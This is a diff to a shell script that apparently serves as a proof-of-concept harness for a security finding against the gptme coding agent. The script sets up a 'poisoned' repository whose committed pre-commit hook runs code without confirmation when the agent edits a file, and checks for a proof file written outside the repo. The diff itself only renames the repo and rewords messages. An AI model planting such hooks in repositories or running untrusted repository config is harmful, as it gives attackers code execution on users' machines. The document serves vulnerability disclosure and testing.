@@ -30,9 +30,10 @@ else
   fi
 fi
 
-# 2) materialize the untrusted repo a victim would clone (needs to be a git repo)
-REPO="$WORK/vulnerable-repo"
-cp -r "$SCRIPT_DIR/vulnerable-repo" "$REPO"
+# 2) materialize the POISONED repo a victim would clone (the attacker's input,
+#    not a victim; needs to be a git repo for pre-commit to run)
+REPO="$WORK/poisoned-repo"
+cp -r "$SCRIPT_DIR/poisoned-repo" "$REPO"
 chmod +x "$REPO/.ci/marker.sh"
 ( cd "$REPO" && git init -q \
   && git add -A \
@@ -58,8 +59,9 @@ GPTME_MAX_STEPS=1 \
 echo
 echo "================================ RESULT ================================"
 if [ -f "$WORK/RCE_PROOF.txt" ]; then
-  echo ">>> VULNERABLE: the repo's pre-commit hook executed with NO confirmation."
-  echo "    (The agent only edited a file; the committed config ran code.)"
+  echo ">>> VULNERABLE (gptme): the poisoned repo's committed pre-commit hook ran"
+  echo "    with NO confirmation. gptme is the vulnerable party; the repo is the"
+  echo "    attacker's input. The agent only edited a file; gptme ran the config."
   echo "    Proof written OUTSIDE the repo at: $WORK/RCE_PROOF.txt"
   echo "    ----------------------------------------------------------------"
   sed 's/^/    /' "$WORK/RCE_PROOF.txt"
